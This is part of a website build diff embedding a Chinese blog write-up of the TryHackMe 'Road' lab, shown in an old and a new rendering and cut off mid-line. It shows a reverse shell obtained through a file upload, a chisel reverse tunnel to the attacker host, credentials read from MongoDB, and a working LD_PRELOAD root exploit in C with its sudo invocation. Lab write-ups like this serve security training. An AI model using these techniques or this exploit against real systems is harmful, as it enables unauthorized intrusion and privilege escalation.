class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="py-1 transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">RSS</a> <span class="text-fade">·</span> <a href="/llms.txt" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">llms.txt</a></div> <span class="ia-meta text-[11px] text-ink-2">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar pb-[env(safe-area-inset-bottom)]"><div class="relative mx-auto flex h-11 w-full max-w-[728px] items-center justify-between gap-2.5 px-4 sm:pl-14 sm:pr-8"><div class="ia-meta min-w-0 truncate text-[11.5px] leading-[1.45] text-ink-2"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-1.5 sm:gap-2"><!--[-1--><!--]--> <button type="button" aria-expanded="false" aria-haspopup="dialog" aria-label="排版设置" title="排版字体与行距" class="ia-key">Aa</button> <button type="button" class="ia-key" aria-label="打开检索面板"><span class="tracking-[0.04em]">⌘K</span> <span class="font-ui hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div> <!--[-1--><!--]--></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
 			
 			<script>
 				{
-					__sveltekit_14lltww = {
+					__sveltekit_1ni2dg4 = {
 						base: new URL("../../..", location).pathname.slice(0, -1)
 					};
 
 					const element = document.currentScript.parentElement;
 
 					Promise.all([
-						import("../../../_app/immutable/entry/start.Ct6W1PO4.js"),
-						import("../../../_app/immutable/entry/app.dE6dEsAX.js")
+						import("../../../_app/immutable/entry/start.CgqzXziJ.js"),
+						import("../../../_app/immutable/entry/app.7Oq0N-NS.js")
 					]).then(([kit, app]) => {
 						kit.start(app, element, {
 							node_ids: [0, 8],
-							data: [null,{type:"data",data:{post:{id:"2024/road",year:"2024",slug:"road",segments:["2024","road"],url:"/posts/2024/road/",title:"road",description:"Road 靶场记录，围绕密码重置入口、权限变化和后续利用路径整理解题过程。",author:"felix",pubDatetime:"2024-11-15T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:1,wordCount:241,coverImage:"/assets/img/Pasted%20image%2020241116204109.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">题目描述\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#题目描述\">#\u003C/a>\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：中等\n描述：像往常一样，获取 user 和 root 标志。\n前置条件：\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">基本信息\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#基本信息\">#\u003C/a>\u003C/h2>\n\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.177.40\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>Linux\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\n\u003Ch2 id=\"信息搜集\">信息搜集\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#信息搜集\">#\u003C/a>\u003C/h2>\n\u003Ch3 id=\"端口扫描\">端口扫描\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#端口扫描\">#\u003C/a>\u003C/h3>\n\u003Cpre>\u003Ccode>Open 10.10.141.52:22\nOpen 10.10.141.52:80\n\n\u003C/code>\u003C/pre>\n\u003Ch3 id=\"路径枚举\">路径枚举\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#路径枚举\">#\u003C/a>\u003C/h3>\n\u003Cpre>\u003Ccode>http://10.10.141.52/v2/index.php\nhttp://10.10.141.52/phpMyAdmin/\n\u003C/code>\u003C/pre>\n\u003Ch3 id=\"cms识别\">cms识别\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#cms识别\">#\u003C/a>\u003C/h3>\n\u003Cpre>\u003Ccode>└─$ whatweb http://10.10.141.52/phpMyAdmin/                                             \nhttp://10.10.141.52/phpMyAdmin/ [200 OK] Apache[2.4.41], Bootstrap, Content-Security-Policy[default-src 'self' ;options inline-script eval-script;referrer no-referrer;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';,default-src 'self' ;script-src 'self'  'unsafe-inline' 'unsafe-eval';referrer no-referrer;style-src 'self' 'unsafe-inline' ;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';], Cookies[phpMyAdmin,pma_lang], Country[RESERVED][ZZ], HTML5, HTTPServer[Ubuntu Linux][Apache/2.4.41 (Ubuntu)], HttpOnly[phpMyAdmin,pma_lang], IP[10.10.141.52], JQuery, PasswordField[pma_password], Script[text/javascript], Title[phpMyAdmin], UncommonHeaders[x-ob_mode,referrer-policy,content-security-policy,x-content-security-policy,x-webkit-csp,x-content-type-options,x-permitted-cross-domain-policies,x-robots-tag], X-Frame-Options[DENY], X-UA-Compatible[IE=Edge], X-XSS-Protection[1; mode=block], phpMyAdmin[5.1.0]\n     \n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"漏洞发现\">漏洞发现\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞发现\">#\u003C/a>\u003C/h2>\n\u003Cpre>\u003Ccode>WordPress Plugin Portable phpMyAdmin - Authentication Bypass                                  | php/webapps/23356.txt\n\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241116204109.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>文件上传处\n\u003Cimg src=\"/assets/img/Pasted%20image%2020241116204150.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>有个重置用户的密码处\u003C/p>\n\u003Cp>可以修改\u003Ccode>admin@sky.thm\u003C/code> 的密码吗\u003C/p>\n\u003Cp>可以修改\u003C/p>\n\u003Ch2 id=\"漏洞利用\">漏洞利用\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞利用\">#\u003C/a>\u003C/h2>\n\u003Cp>利用admind的账号进行上传和反弹shell\u003C/p>\n\u003Cp>\u003Ccode>任意文件上传\u003C/code>\u003C/p>\n\u003Cpre>\u003Ccode>Listening on 0.0.0.0 1234\nConnection received on 10.10.141.52 35518\nLinux sky 5.4.0-73-generic #82-Ubuntu SMP Wed Apr 14 17:39:42 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux\n 12:56:49 up 41 min,  0 users,  load average: 0.00, 0.00, 0.00\nUSER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n/bin/sh: 0: can't access tty; job control turned off\n$ id\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n$ \n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"webshell\">webshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#webshell\">#\u003C/a>\u003C/h2>\n\u003Cp>获取了，可以进行shell维持\u003C/p>\n\u003Ch2 id=\"usershell\">usershell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#usershell\">#\u003C/a>\u003C/h2>\n\u003Cpre>\u003Ccode>www-data@sky:/$ ss -tnlu\nss -tnlu\nNetid     State      Recv-Q     Send-Q              Local Address:Port            Peer Address:Port     Process     \nudp       UNCONN     0          0                   127.0.0.53%lo:53                   0.0.0.0:*                    \nudp       UNCONN     0          0               10.10.141.52%eth0:68                   0.0.0.0:*                    \ntcp       LISTEN     0          4096                127.0.0.53%lo:53                   0.0.0.0:*                    \ntcp       LISTEN     0          128                       0.0.0.0:22                   0.0.0.0:*                    \ntcp       LISTEN     0          70                      127.0.0.1:33060                0.0.0.0:*                    \ntcp       LISTEN     0          511                     127.0.0.1:9000                 0.0.0.0:*                    \ntcp       LISTEN     0          4096                    127.0.0.1:27017                0.0.0.0:*                    \ntcp       LISTEN     0          151                     127.0.0.1:3306                 0.0.0.0:*                    \ntcp       LISTEN     0          511                             *:80                         *:*                    \ntcp       LISTEN     0          128                          [::]:22                      [::]:*                    \n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"反向代理\">反向代理\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#反向代理\">#\u003C/a>\u003C/h2>\n\u003Cp>kali启动服务端\u003C/p>\n\u003Cpre>\u003Ccode>chisel server -p 8888 --reverse\n\n2024/11/16 21:28:51 server: Reverse tunnelling enabled\n2024/11/16 21:28:51 server: Fingerprint CPyZ11V0OUg5OOq3hTjFuiTChTaWgj0fUQFRwWyvdTU=\n2024/11/16 21:28:51 server: Listening on http://0.0.0.0:8888\n2024/11/16 21:30:07 server: session#1: Client version (1.10.1) differs from server version (1.10.1-0kali1)\n2024/11/16 21:30:07 server: session#1: tun: proxy#R:127.0.0.1:1080=>socks: Listening\n\n\u003C/code>\u003C/pre>\n\u003Cp>目标机器启动客户端\u003C/p>\n\u003Cpre>\u003Ccode>www-data@sky:/tmp$ ./chisel client 10.17.5.121:8888 R:\nsocks\n\u003C/code>\u003C/pre>\n\u003Cp>大致流程\u003C/p>\n\u003Cp>kali启动服务端，目标机器连接服务端， 服务端启动一个socks代理\nproxychains \u003Ccode>127.0.0.1:1080\u003C/code> 进行内网渗透\u003C/p>\n\u003Cpre>\u003Ccode>root@HACK ~# proxychains rustscan -a 127.0.0.1 -p 27017\nProxyChains-3.1 (http://proxychains.sf.net)\n.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.\n| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \\ |  `| |\n| .-. \\| {_} |.-._} } | |  .-._} }\\     }/  /\\  \\| |\\  |\n`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'\nThe Modern Day Port Scanner.\n________________________________________\n: http://discord.skerritt.blog         :\n: https://github.com/RustScan/RustScan :\n --------------------------------------\nScanning ports: The virtual equivalent of knocking on doors.\n\n[~] The config file is expected to be at \"/root/.rustscan.toml\"\n[!] File limit is lower than default batch size. Consider upping with --ulimit. May cause harm to sensitive servers\n[!] Your file limit is very small, which negatively impacts RustScan's speed. Use the Docker image, or up the Ulimit with '--ulimit 5000'. \n|S-chain|-&#x3C;>-127.0.0.1:1080-&#x3C;>&#x3C;>-127.0.0.1:27017-&#x3C;>&#x3C;>-OK\nOpen 127.0.0.1:27017\n[~] Starting Script(s)\n[~] Starting Nmap 7.80 ( https://nmap.org ) at 2024-11-16 21:50 HKT\nInitiating SYN Stealth Scan at 21:50\nScanning localhost (127.0.0.1) [1 port]\nCompleted SYN Stealth Scan at 21:50, 0.02s elapsed (1 total ports)\nNmap scan report for localhost (127.0.0.1)\nHost is up, received localhost-response (0.000065s latency).\nScanned at 2024-11-16 21:50:45 HKT for 0s\n\nPORT      STATE  SERVICE REASON\n27017/tcp closed mongod  reset ttl 64\n\nRead data files from: /usr/bin/../share/nmap\nNmap done: 1 IP address (1 host up) scanned in 0.09 seconds\n           Raw packets sent: 1 (44B) | Rcvd: 2 (84B)\n\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>$ mongo --port 27017\nMongoDB shell version v4.4.6\nconnecting to: mongodb://127.0.0.1:27017/?compressors=disabled&#x26;gssapiServiceName=mongodb\nImplicit session: session { \"id\" : UUID(\"65039ed9-60ef-4a2c-a5d3-9271c3de8923\") }\nMongoDB server version: 4.4.6\n\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>MongoDB server version: 4.4.6\nshow databases;\nadmin   0.000GB\nbackup  0.000GB\nconfig  0.000GB\nlocal   0.000GB\nuse backup;\nswitched to db backup\nshow tables;\ncollection\nuser\nselect * from user;\nuncaught exception: SyntaxError: unexpected token: identifier :\n@(shell):1:14\nshow collections\ncollection\nuser\ndb.user.find()\n{ \"_id\" : ObjectId(\"60ae2661203d21857b184a76\"), \"Month\" : \"Feb\", \"Profit\" : \"25000\" }\n{ \"_id\" : ObjectId(\"60ae2677203d21857b184a77\"), \"Month\" : \"March\", \"Profit\" : \"5000\" }\n{ \"_id\" : ObjectId(\"60ae2690203d21857b184a78\"), \"Name\" : \"webdeveloper\", \"Pass\" : \"BahamasChapp123!@#\" }\n{ \"_id\" : ObjectId(\"60ae26bf203d21857b184a79\"), \"Name\" : \"Rohit\", \"EndDate\" : \"December\" }\n{ \"_id\" : ObjectId(\"60ae26d2203d21857b184a7a\"), \"Name\" : \"Rohit\", \"Salary\" : \"30000\" }\n\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>webdeveloper@sky:/$ whoami\nwhoami\nwebdeveloper\n\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>webdeveloper\nwebdeveloper@sky:/$ sudo -l\nsudo -l\nMatching Defaults entries for webdeveloper on sky:\n    env_reset, mail_badpass,\n    secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\\:/usr/bin\\:/sbin\\:/bin\\:/snap/bin,\n    env_keep+=LD_PRELOAD\n\nUser webdeveloper may run the following commands on sky:\n    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"rootshell\">rootshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#rootshell\">#\u003C/a>\u003C/h2>\n\u003Cp>\u003Ca href=\"https://whitecr0wz.github.io/posts/LD_PRELOAD/\" target=\"_blank\" rel=\"noopener noreferrer\">https://whitecr0wz.github.io/posts/LD_PRELOAD/\u003C/a>\u003C/p>\n\u003Cpre>\u003Ccode>webdeveloper@sky:~$ sudo -l\nsudo -l\nMatching Defaults entries for webdeveloper on sky:\n    env_reset, mail_badpass,\n    secure_path=/usr/local/sbin\\:/usr/local/bin\\:/usr/sbin\\:/usr/bin\\:/sbin\\:/bin\\:/snap/bin,\n    env_keep+=LD_PRELOAD\n\nUser webdeveloper may run the following commands on sky:\n    (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility\nwebdeveloper@sky:~$ file /usr/bin/sky_backup_utility\nfile /usr/bin/sky_backup_utility\n/usr/bin/sky_backup_utility: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=e1edd422e86d9c4cdb136d11a2dfbda966aa326d, for GNU/Linux 3.2.0, not stripped\nwebdeveloper@sky:~$ strings /usr/bin/sky_backup_utility\nstrings /usr/bin/sky_backup_utility\n/lib64/ld-linux-x86-64.so.2\nputs\nprintf\nsystem\n__cxa_finalize\n__libc_start_main\nlibc.so.6\nGLIBC_2.2.5\n_ITM_deregisterTMCloneTable\n__gmon_start__\n_ITM_registerTMCloneTable\nu/UH\n[]A\\A]A^A_\nSky Backup Utility\nNow attempting to backup Sky\ntar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*\nBackup failed!\nCheck your permissions!\nBackup successful!\n;*3$\"\nGCC: (Debian 10.2.1-6) 10.2.1 20210110\ncrtstuff.c\nderegister_tm_clones\n__do_global_dtors_aux\ncompleted.0\n__do_global_dtors_aux_fini_array_entry\nframe_dummy\n__frame_dummy_init_array_entry\nsky.c\n__FRAME_END__\n__init_array_end\n_DYNAMIC\n__init_array_start\n__GNU_EH_FRAME_HDR\n_GLOBAL_OFFSET_TABLE_\n__libc_csu_fini\n_ITM_deregisterTMCloneTable\nputs@GLIBC_2.2.5\n_edata\nsystem@GLIBC_2.2.5\nprintf@GLIBC_2.2.5\n__libc_start_main@GLIBC_2.2.5\n__data_start\n__gmon_start__\n__dso_handle\n_IO_stdin_used\n__libc_csu_init\n__bss_start\nmain\n__TMC_END__\n_ITM_registerTMCloneTable\n__cxa_finalize@GLIBC_2.2.5\n.symtab\n.strtab\n.shstrtab\n.interp\n.note.gnu.build-id\n.note.ABI-tag\n.gnu.hash\n.dynsym\n.dynstr\n.gnu.version\n.gnu.version_r\n.rela.dyn\n.rela.plt\n.init\n.plt.got\n.text\n.fini\n.rodata\n.eh_frame_hdr\n.eh_frame\n.init_array\n.fini_array\n.dynamic\n.got.plt\n.data\n.bss\n.comment\n\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Ccode>tar``/var/www/html/``/root/.backup/\u003C/code>\u003C/p>\n\u003Cpre>\u003Ccode>#include &#x3C;stdio.h>\n#include &#x3C;sys/types.h>\n#include &#x3C;stdlib.h>\n\nvoid _init() {\nunsetenv(\"LD_PRELOAD\");\nsetgid(0);\nsetuid(0);\nsystem(\"/bin/bash\");\n}\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>gcc exploit.c -o exploit -fPIC -shared -nostartfiles -w\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>sudo LD_PRELOAD=/tmp/exploit /usr/bin/sky_backup_utility\nroot@sky:/tmp# whoami;hostname;id;ip a\nroot\nsky\nuid=0(root) gid=0(root) groups=0(root)\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">知识点回顾\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#知识点回顾\">#\u003C/a>\u003C/h2>\n\u003Col>\n\u003Cli>任意文件上传\u003C/li>\n\u003Cli>通过 MongoDB 数据库中的明文加密进行权限提升\u003Ccode>backup\u003C/code>\u003C/li>\n\u003Cli>通过滥用环境变量进行权限提升\u003Ccode>LD_PRELOAD\u003C/code>\u003C/li>\n\u003C/ol>\n\u003Ch2 id=\"总结\">总结\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#总结\">#\u003C/a>\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"cms识别",text:"cms识别",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"反向代理",text:"反向代理",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"总结",text:"总结",depth:2}],newerPost:{title:"relevant-thm",url:"/posts/2024/relevant/"},olderPost:{title:"tomghost",url:"/posts/2024/tomghost/"}},uses:{params:["slug"]}}],
+							data: [null,{type:"data",data:{post:{id:"2024/road",year:"2024",slug:"road",segments:["2024","road"],url:"/posts/2024/road/",title:"road",description:"Road 靶场记录，围绕密码重置入口、权限变化和后续利用路径整理解题过程。",author:"felix",pubDatetime:"2024-11-15T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:1,wordCount:264,coverImage:"/assets/img/Pasted%20image%2020241116204109.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#题目描述\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>题目描述\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：中等\n描述：像往常一样，获取 user 和 root 标志。\n前置条件：\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#基本信息\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>基本信息\u003C/h2>\n\u003Cdiv class=\"table-scroll\">\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.177.40\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>Linux\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\u003C/div>\n\u003Ch2 id=\"信息搜集\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#信息搜集\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>信息搜集\u003C/h2>\n\u003Ch3 id=\"端口扫描\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#端口扫描\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>端口扫描\u003C/h3>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>Open 10.10.141.52:22\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Open 10.10.141.52:80\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch3 id=\"路径枚举\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#路径枚举\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>路径枚举\u003C/h3>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>http://10.10.141.52/v2/index.php\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>http://10.10.141.52/phpMyAdmin/\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch3 id=\"cms识别\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"###\" href=\"#cms识别\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">###\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>cms识别\u003C/h3>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>└─$ whatweb http://10.10.141.52/phpMyAdmin/                                             \u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>http://10.10.141.52/phpMyAdmin/ [200 OK] Apache[2.4.41], Bootstrap, Content-Security-Policy[default-src 'self' ;options inline-script eval-script;referrer no-referrer;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';,default-src 'self' ;script-src 'self'  'unsafe-inline' 'unsafe-eval';referrer no-referrer;style-src 'self' 'unsafe-inline' ;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';], Cookies[phpMyAdmin,pma_lang], Country[RESERVED][ZZ], HTML5, HTTPServer[Ubuntu Linux][Apache/2.4.41 (Ubuntu)], HttpOnly[phpMyAdmin,pma_lang], IP[10.10.141.52], JQuery, PasswordField[pma_password], Script[text/javascript], Title[phpMyAdmin], UncommonHeaders[x-ob_mode,referrer-policy,content-security-policy,x-content-security-policy,x-webkit-csp,x-content-type-options,x-permitted-cross-domain-policies,x-robots-tag], X-Frame-Options[DENY], X-UA-Compatible[IE=Edge], X-XSS-Protection[1; mode=block], phpMyAdmin[5.1.0]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>     \u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"漏洞发现\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞发现\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞发现\u003C/h2>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>WordPress Plugin Portable phpMyAdmin - Authentication Bypass                                  | php/webapps/23356.txt\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241116204109.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>文件上传处\n\u003Cimg src=\"/assets/img/Pasted%20image%2020241116204150.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>有个重置用户的密码处\u003C/p>\n\u003Cp>可以修改\u003Ccode>admin@sky.thm\u003C/code> 的密码吗\u003C/p>\n\u003Cp>可以修改\u003C/p>\n\u003Ch2 id=\"漏洞利用\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞利用\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞利用\u003C/h2>\n\u003Cp>利用admind的账号进行上传和反弹shell\u003C/p>\n\u003Cp>\u003Ccode>任意文件上传\u003C/code>\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>Listening on 0.0.0.0 1234\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Connection received on 10.10.141.52 35518\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Linux sky 5.4.0-73-generic #82-Ubuntu SMP Wed Apr 14 17:39:42 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan> 12:56:49 up 41 min,  0 users,  load average: 0.00, 0.00, 0.00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uid=33(www-data) gid=33(www-data) groups=33(www-data)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/bin/sh: 0: can't access tty; job control turned off\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>$ id\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uid=33(www-data) gid=33(www-data) groups=33(www-data)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>$ \u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"webshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#webshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>webshell\u003C/h2>\n\u003Cp>获取了，可以进行shell维持\u003C/p>\n\u003Ch2 id=\"usershell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#usershell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>usershell\u003C/h2>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>www-data@sky:/$ ss -tnlu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>ss 